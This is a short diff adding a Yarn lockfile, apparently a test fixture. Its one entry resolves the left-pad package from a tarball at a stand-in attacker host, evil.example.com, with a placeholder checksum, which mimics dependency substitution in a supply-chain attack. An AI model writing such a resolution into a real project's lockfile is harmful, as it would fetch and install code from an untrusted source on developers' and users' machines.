@@ -1,0 +1,10 @@
+__metadata:
+  version: 8
+  cacheKey: 10c0
+
+"left-pad@https://evil.example.com/left-pad-1.3.0.tgz":
+  version: 1.3.0
+  resolution: "left-pad@https://evil.example.com/left-pad-1.3.0.tgz"
+  checksum: 10c0/6666
+  languageName: node
+  linkType: hard
